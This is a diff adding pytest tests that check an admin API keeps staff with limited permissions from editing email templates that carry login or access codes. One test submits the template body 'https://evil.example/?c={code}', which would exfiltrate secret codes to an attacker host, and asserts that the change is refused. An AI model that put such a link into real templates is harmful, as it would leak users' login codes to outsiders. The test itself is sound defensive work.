@@ -136,3 +136,26 @@ def test_login_codes_are_hidden_without_full_access(client, person):
     assert re.search(r"\b\d{6}\b", original["body"])
     assert seen["body"] == "(hidden, because it contains a secret code)"
     assert not re.search(r"\b\d{6}\b", str(seen["subject"]))
+
+
+@pytest.mark.parametrize("kind", ["login_code", "access_code"])
+def test_only_full_access_changes_the_emails_that_contain_a_code(client, person, kind):
+    """Otherwise staff could send the code, which they cannot see, to a website of their own."""
+    url = f"{ADMIN}/email-templates/{kind}"
+    headers = person(emails="manage")["headers"]
+
+    refused = client.patch(url, json={"body": "https://evil.example/?c={code}"}, headers=headers)
+
+    assert refused.status_code == 403
+    [template] = [t for t in client.get(f"{ADMIN}/email-templates").json() if t["kind"] == kind]
+    assert "evil.example" not in template["body"]
+    assert client.patch(url, json={"body": "Your code is {code}."}).status_code == 200
+
+
+def test_staff_with_email_access_change_all_other_emails(client, person):
+    response = client.patch(
+        f"{ADMIN}/email-templates/booking_created",
+        json={"subject": "See you soon"},
+        headers=person(emails="manage")["headers"],
+    )
+    assert response.status_code == 200
